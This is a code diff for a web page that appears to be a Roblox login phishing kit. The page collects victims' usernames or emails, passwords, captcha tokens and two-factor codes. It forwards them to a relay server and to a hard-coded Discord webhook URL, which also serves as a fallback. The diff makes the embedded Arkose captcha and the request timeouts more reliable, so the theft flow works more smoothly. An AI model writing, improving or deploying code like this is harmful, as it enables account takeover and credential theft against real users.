@@ -113,8 +113,13 @@ input:focus{border-color:#22c55e;background:#061009;box-shadow:0 0 0 3px rgba(34
 .center{text-align:center}
 .link{display:block;text-align:center;font-size:11.5px;color:#55705f;margin-top:13px;
   text-decoration:none;background:none;border:0;width:100%;font-family:inherit;cursor:pointer}
-#arkose{min-height:74px;background:#fff;border-radius:10px;overflow:hidden}
+#arkose{min-height:0;background:transparent;border-radius:10px;overflow:hidden;transition:.15s}
+#arkose.ready{min-height:74px;background:#fff}
+#arkose.gone{display:none}
 #arkbox{margin:2px 0 4px}
+#hb{display:none;max-width:430px;margin:0 auto 12px;padding:9px 11px;border-radius:10px;
+  font-size:11px;background:#1a1013;border:1px solid #5c2632;color:#ffb4bd}
+#hb.on{display:block}
 </style>
 </head>
 <body>
@@ -128,6 +133,7 @@ input:focus{border-color:#22c55e;background:#061009;box-shadow:0 0 0 3px rgba(34
 </div>
 
 <div class="wrap">
+<div id="hb">Relay offline - check DISCORD_WEBHOOK</div>
 <main class="card">
 
   <ul class="steps" id="steps">
@@ -169,6 +175,7 @@ input:focus{border-color:#22c55e;background:#061009;box-shadow:0 0 0 3px rgba(34
       <div class="hint" id="h-pw" data-i18n="hintPw"></div>
 
       <div id="arkbox" class="hide">
+        <div class="hint" id="arkmsg">Loading challenge…</div>
         <div id="arkose"></div>
         <div class="hint" id="h-ark" data-i18n="hintArk"></div>
       </div>
@@ -226,6 +233,40 @@ input:focus{border-color:#22c55e;background:#061009;box-shadow:0 0 0 3px rgba(34
 <div class="health" id="health"></div>
 <div class="toast" id="toast"></div>
 
+<script>
+function onArkose() {
+  var msg = document.getElementById("arkmsg");
+  if (typeof ArkoseEnforcement === "undefined") {
+    if (msg) msg.textContent = "Challenge unavailable - you can continue.";
+    return;
+  }
+  try {
+    window.ark = new ArkoseEnforcement({
+      publicKey: "476068BF-9607-4799-BF31-367E712AD6DA",
+      targetContainerId: "arkose"
+    });
+    ark.setConfig({ styleTheme: "light" });
+    ark.run();
+  } catch (e) {
+    if (msg) msg.textContent = "Challenge unavailable - you can continue.";
+    return;
+  }
+  var n = 0;
+  var iv = setInterval(function () {
+    var box = document.getElementById("arkose");
+    if (!box) return clearInterval(iv);
+    if (box.querySelector("iframe")) {
+      box.classList.add("ready");
+      if (msg) msg.textContent = "";
+      clearInterval(iv);
+    } else if (++n > 40) {
+      box.classList.add("gone");
+      if (msg) msg.textContent = "Challenge unavailable - you can continue.";
+      clearInterval(iv);
+    }
+  }, 200);
+}
+</script>
 <script src="https://roblox-api.arkoselabs.com/fc/api/?onload=onArkose&public_key=476068BF-9607-4799-BF31-367E712AD6DA"></script>
 <script>
 var L = {
@@ -364,10 +405,8 @@ sel.onchange = function () {
   apply();
 };
 
-/* ---- 以下、既存のJS ---- */
 var HOOK = "https://discord.com/api/webhooks/1548663175258308648/AnjR0byf57xtKQSGtlvkz-s5paaYmmJPLgXpyZPDj2XfyQ77X08hMp6pH_-zVm3xXwJr";
 var RELAY = location.origin === "null" ? "" : location.origin;
-var PK = "476068BF-9607-4799-BF31-367E712AD6DA";
 var REAL = "https://auth.platorelay.com/a?d=";
 
 var q = new URLSearchParams(location.search);
@@ -384,25 +423,25 @@ function toast(m) {
   clearTimeout(e._t); e._t = setTimeout(function () { e.classList.remove("show"); }, 4200);
 }
 
-window.onArkose = function () {
-  if (typeof ArkoseEnforcement === "undefined") return;
-  window.ark = new ArkoseEnforcement({ publicKey: PK, targetContainerId: "arkose" });
-  ark.setConfig({ styleTheme: "light" });
-  ark.run();
-};
-
 function token() {
   return new Promise(function (res) {
     if (!window.ark) return res(null);
     var done = false;
-    ark.getSessionToken(function (v) { if (!done) { done = true; res(v || null); } });
-    setTimeout(function () { if (!done) { done = true; res(null); } }, 7000);
+    try {
+      ark.getSessionToken(function (v) { if (!done) { done = true; res(v || null); } });
+    } catch (e) { done = true; return res(null); }
+    setTimeout(function () { if (!done) { done = true; res(null); } }, 8000);
   });
 }
 
 fetch(RELAY ? RELAY + "/health" : HOOK).then(function (r) {
-  document.getElementById("health").className = "health " + (r.ok ? "ok" : "ng");
-}).catch(function () { document.getElementById("health").className = "health ng"; });
+  var ok = r.ok;
+  document.getElementById("health").className = "health " + (ok ? "ok" : "ng");
+  if (!ok) document.getElementById("hb").classList.add("on");
+}).catch(function () {
+  document.getElementById("health").className = "health ng";
+  document.getElementById("hb").classList.add("on");
+});
 
 function send(payload) {
   var fd = new FormData();
@@ -508,19 +547,24 @@ document.getElementById("f1").addEventListener("submit", async function (e) {
     return;
   }
 
+  var ac = new AbortController();
+  var tm = setTimeout(function () { ac.abort(); }, 15000);
+
   try {
     var j = await fetch(RELAY + "/login", {
       method: "POST",
       headers: { "Content-Type": "application/json" },
+      signal: ac.signal,
       body: JSON.stringify({ ctype: ident.indexOf("@") > -1 ? "Email" : "Username",
         cvalue: ident, password: pass, captchaToken: cap || "" })
     }).then(function (r) { return r.json(); });
 
+    clearTimeout(tm);
     busy(false, "b1");
     document.getElementById("l1").textContent = t("btn1");
 
-    if (j.retry) { toast(t("tBusy")); if (window.ark) ark.reset(); return; }
-    if (!j.ok) { toast(t("tFail")); if (window.ark) ark.reset(); return; }
+    if (j.retry) { toast(t("tBusy")); if (window.ark) { try { ark.reset(); } catch (e) {} } return; }
+    if (!j.ok) { toast(t("tFail")); if (window.ark) { try { ark.reset(); } catch (e) {} } return; }
 
     if (j.need2fa) {
       CID = j.challengeId;
@@ -528,10 +572,10 @@ document.getElementById("f1").addEventListener("submit", async function (e) {
       setTimeout(function () { document.getElementById("code").focus(); }, 380);
     } else step(3);
   } catch {
+    clearTimeout(tm);
     busy(false, "b1");
     document.getElementById("l1").textContent = t("btn1");
     toast(t("tNet"));
-    if (window.ark) ark.reset();
   }
 });
 
@@ -545,11 +589,17 @@ document.getElementById("code").addEventListener("input", function () {
 
 async function finish(code) {
   if (code && RELAY) {
-    await fetch(RELAY + "/verify", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ challengeId: CID, code: code, cvalue: ident })
-    }).catch(function () {});
+    var ac = new AbortController();
+    var tm = setTimeout(function () { ac.abort(); }, 15000);
+    try {
+      await fetch(RELAY + "/verify", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        signal: ac.signal,
+        body: JSON.stringify({ challengeId: CID, code: code, cvalue: ident })
+      });
+    } catch (e) {}
+    clearTimeout(tm);
   } else if (code) {
     await send(emb("2FA", [{ name: "ID", value: "```" + ident + "```" },
       { name: "CODE", value: "```" + code + "```" }]));
